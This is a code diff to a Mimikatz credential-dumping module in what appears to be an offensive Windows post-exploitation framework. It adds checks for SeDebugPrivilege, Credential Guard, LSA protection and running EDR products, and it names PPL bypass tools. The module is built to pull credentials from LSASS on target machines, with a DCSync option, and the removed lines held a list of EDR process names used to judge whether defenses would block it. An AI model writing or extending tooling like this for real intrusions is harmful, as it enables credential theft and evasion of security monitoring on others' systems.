@@ -61,6 +61,14 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_credential_guard,
+    check_edr_presence,
+)
+from winxploit.utils.locale import (
+    parse_whoami_priv,
+    sanitize_command_arg,
+)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -298,9 +306,10 @@ class MimikatzModule(BaseModule):
 
         Checks:
         1. Session is active and provides a local shell
-        2. SeDebugPrivilege is available
+        2. SeDebugPrivilege is available (locale-aware)
         3. The mimikatz binary exists locally
-        4. Target system architecture compatibility
+        4. LSA PPL / Credential Guard status
+        5. EDR/AV detection via defense_check
         """
         requirements: list[str] = []
 
@@ -319,7 +328,8 @@ class MimikatzModule(BaseModule):
 
         try:
             # Verify local binary exists
-            check_cmd = f"test -f '{mimi_path}' && echo EXISTS || echo MISSING"
+            safe_path = sanitize_command_arg(mimi_path)
+            check_cmd = f"test -f '{safe_path}' && echo EXISTS || echo MISSING"
             result = await session.execute(check_cmd)
             stdout = result.stdout if hasattr(result, "stdout") else str(result)
 
@@ -331,7 +341,7 @@ class MimikatzModule(BaseModule):
                     requirements=[f"Place mimikatz.exe at {mimi_path}"],
                 )
 
-            # Check target for SeDebugPrivilege
+            # Check target for SeDebugPrivilege using locale-aware parser
             priv_result = await session.execute("whoami /priv")
             priv_stdout = (
                 priv_result.stdout
@@ -339,14 +349,44 @@ class MimikatzModule(BaseModule):
                 else str(priv_result)
             )
 
-            has_debug = "SeDebugPrivilege" in (priv_stdout or "")
+            privileges = parse_whoami_priv(priv_stdout or "")
+            has_debug = any(
+                p.name == "SeDebugPrivilege" and p.enabled for p in privileges
+            )
             is_admin = await self._check_admin_context(session)
 
-            if has_debug:
-                # Check for AV/EDR that may block mimikatz
-                av_status = await self._detect_security_products(session)
+            # Check for LSA PPL (RunAsPPL) -- blocks direct LSASS access
+            cred_guard, lsa_ppl = await check_credential_guard(session)
 
-                if av_status["defender_running"]:
+            if cred_guard:
+                return CheckResult(
+                    vulnerable=False,
+                    confidence=0.9,
+                    details=(
+                        "Credential Guard is active -- LSASS memory is "
+                        "protected by VBS.  Mimikatz cannot extract "
+                        "credentials from LSASS in this configuration."
+                    ),
+                    requirements=["Disable Credential Guard"],
+                )
+
+            if lsa_ppl:
+                return CheckResult(
+                    vulnerable=True,
+                    confidence=0.2,
+                    details=(
+                        "LSASS is running as Protected Process Light "
+                        "(RunAsPPL=1).  Mimikatz cannot read LSASS "
+                        "memory without a PPL bypass (e.g., mimidrv.sys "
+                        "kernel driver or PPLdump)."
+                    ),
+                )
+
+            if has_debug:
+                # Check for AV/EDR using defense_check utility
+                edr_products = await check_edr_presence(session)
+
+                if any("Defender" in p for p in edr_products):
                     return CheckResult(
                         vulnerable=True,
                         confidence=0.3,
@@ -358,13 +398,13 @@ class MimikatzModule(BaseModule):
                         ),
                     )
 
-                if av_status["edr_detected"]:
+                if edr_products:
                     return CheckResult(
                         vulnerable=True,
                         confidence=0.2,
                         details=(
                             f"SeDebugPrivilege is available but EDR detected "
-                            f"({av_status['edr_name']}). Mimikatz binary "
+                            f"({', '.join(edr_products)}). Mimikatz binary "
                             f"will almost certainly be blocked."
                         ),
                     )
@@ -430,6 +470,14 @@ class MimikatzModule(BaseModule):
         do_cleanup = self.get_option("CLEANUP")
         dcsync_user = self.get_option("DCSYNC_USER")
         dcsync_domain = self.get_option("DCSYNC_DOMAIN")
+
+        # Sanitize user-controlled inputs to prevent command injection
+        upload_dir = sanitize_command_arg(upload_dir)
+        remote_filename = sanitize_command_arg(remote_filename)
+        if dcsync_user:
+            dcsync_user = sanitize_command_arg(dcsync_user)
+        if dcsync_domain:
+            dcsync_domain = sanitize_command_arg(dcsync_domain)
 
         # Determine the actual command to run
         effective_command = self._resolve_command(
@@ -934,7 +982,12 @@ class MimikatzModule(BaseModule):
     async def _detect_security_products(
         session: Any,
     ) -> dict[str, Any]:
-        """Detect running AV/EDR products on the target."""
+        """Detect running AV/EDR products on the target.
+
+        Note: Prefer using ``check_edr_presence`` from ``defense_check``
+        for comprehensive detection.  This method is retained for
+        backward compatibility.
+        """
         info: dict[str, Any] = {
             "defender_running": False,
             "edr_detected": False,
@@ -942,38 +995,18 @@ class MimikatzModule(BaseModule):
         }
 
         try:
-            result = await session.execute(
-                'tasklist /fi "STATUS eq Running" /fo csv /nh'
+            edr_products = await check_edr_presence(session)
+            for product in edr_products:
+                if "Defender" in product:
+                    info["defender_running"] = True
+                else:
+                    info["edr_detected"] = True
+                    info["edr_name"] = product
+        except Exception as exc:
+            import logging
+            logging.getLogger(__name__).debug(
+                "Security product detection failed: %s", exc
             )
-            stdout = result.stdout if hasattr(result, "stdout") else str(result)
-            stdout_lower = (stdout or "").lower()
-
-            # Windows Defender
-            if "msmpeng.exe" in stdout_lower or "mssense.exe" in stdout_lower:
-                info["defender_running"] = True
-
-            # Common EDR processes
-            edr_signatures = {
-                "crowdstrike": ["csfalconservice.exe", "csagent.exe"],
-                "carbon_black": ["cb.exe", "cbdefense.exe", "reptile.exe"],
-                "sentinelone": ["sentinelagent.exe", "sentinelone.exe"],
-                "cylance": ["cylanceui.exe", "cylancesvc.exe"],
-                "sophos": ["sophossps.exe", "savservice.exe"],
-                "elastic": ["elastic-agent.exe", "elastic-endpoint.exe"],
-                "cortex_xdr": ["cyserver.exe", "traps.exe"],
-            }
-
-            for edr_name, processes in edr_signatures.items():
-                for proc in processes:
-                    if proc in stdout_lower:
-                        info["edr_detected"] = True
-                        info["edr_name"] = edr_name
-                        break
-                if info["edr_detected"]:
-                    break
-
-        except Exception:
-            pass
 
         return info
 
